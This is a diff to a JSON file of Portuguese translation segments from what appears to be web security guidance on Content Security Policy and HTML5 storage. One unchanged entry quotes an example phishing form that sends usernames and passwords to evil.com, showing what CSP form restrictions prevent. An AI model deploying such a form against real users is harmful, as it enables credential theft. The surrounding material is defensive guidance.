@@ -100,5 +100,29 @@
     "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
     "hash": "28d63db7298d3264ce4d336a2b47b15c51103b905f5b3509f3f1f6c1b7a53d20",
     "text": "Ao restringir os destinos para os quais os formulários HTML do site podem enviar dados, também se impede que a injeção de formulários de phishing funcione.\n\n```html\n<form method=\"POST\" action=\"https://evil.com/collect\">\n<h3>Session expired! Please login again.</h3>\n<label>Username</label>\n<input type=\"text\" name=\"username\"/>\n\n<label>Password</label>\n<input type=\"password\" name=\"pass\"/>\n\n<input type=\"Submit\" value=\"Login\"/>\n</form>\n```"
+  },
+  "csp-035-001": {
+    "sourceId": "csp",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "a0c829c1c3ea86753e54a0fed7d724f35de7f3261e17536355c54acfabd7692d",
+    "text": "Quando as diretivas `default-src` ou `script-src*` estão ativas, a CSP desabilita por padrão qualquer código JavaScript inserido inline no código-fonte HTML, como neste exemplo:\n\n```javascript\n<script>\nvar foo = \"314\"\n<script>\n```\n\nO código inline pode ser movido para um arquivo JavaScript separado e o código na página passa a ser:\n\n```javascript\n<script src=\"app.js\">\n</script>\n```\n\nCom `app.js` contendo o código `var foo = \"314\"`.\n\nA restrição de código inline também se aplica a `handlers de eventos inline`, de modo que a construção a seguir será bloqueada pela CSP:"
+  },
+  "csp-022-001": {
+    "sourceId": "csp",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "ecbfcc98a3ec48abb711c5df8df62136437166a2182f7b0f809403097f113d1d",
+    "text": "A diretiva `strict-dynamic` pode ser usada como parte de uma CSP estrita em combinação com hashes ou nonces.\n\nSe um bloco de script que possui o hash ou nonce correto cria elementos DOM adicionais e executa JavaScript dentro deles, `strict-dynamic` instrui o navegador a confiar também nesses elementos, sem precisar adicionar explicitamente nonces ou hashes a cada um.\n\nObserve que, embora `strict-dynamic` seja um recurso da CSP nível 3, esse nível é amplamente suportado nos navegadores modernos mais comuns.\n\nPara mais detalhes, consulte [uso de strict-dynamic](https://w3c.github.io/webappsec-csp/#strict-dynamic-usage)."
+  },
+  "csp-017-001": {
+    "sourceId": "csp",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "e9a06a0d58bfb95b402fef416b615690f5e23903bf2ac120335664d3c7473150",
+    "text": "Uma CSP estrita pode ser criada usando um número limitado das [diretivas de busca granulares listadas abaixo](#fetch-directives), juntamente com um de dois mecanismos:\n\n- Baseado em nonce\n- Baseado em hash\n\nA diretiva `strict-dynamic` também pode ser usada opcionalmente para facilitar a implementação de uma CSP estrita.\n\nAs próximas seções fornecem orientações básicas sobre esses mecanismos, mas recomenda-se fortemente seguir as instruções detalhadas e metodológicas do Google para criar uma CSP estrita:\n\n__[Mitigue cross-site scripting (XSS) com uma Content Security Policy (CSP) estrita](https://web.dev/strict-csp/)__"
+  },
+  "html5-006-003": {
+    "sourceId": "html5",
+    "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+    "hash": "d49ef5d710231076a306ae46644fe53a058bc0b1b11fb9ea1ae0dbda7a990266",
+    "text": "a visibilidade de um objeto a um caminho específico, como ocorre com o atributo path dos cookies HTTP; todos os objetos são compartilhados dentro de uma origem e protegidos pela Política de Mesma Origem. Evite hospedar várias aplicações na mesma origem: todas compartilhariam o mesmo objeto localStorage; use subdomínios diferentes."
   }
 }
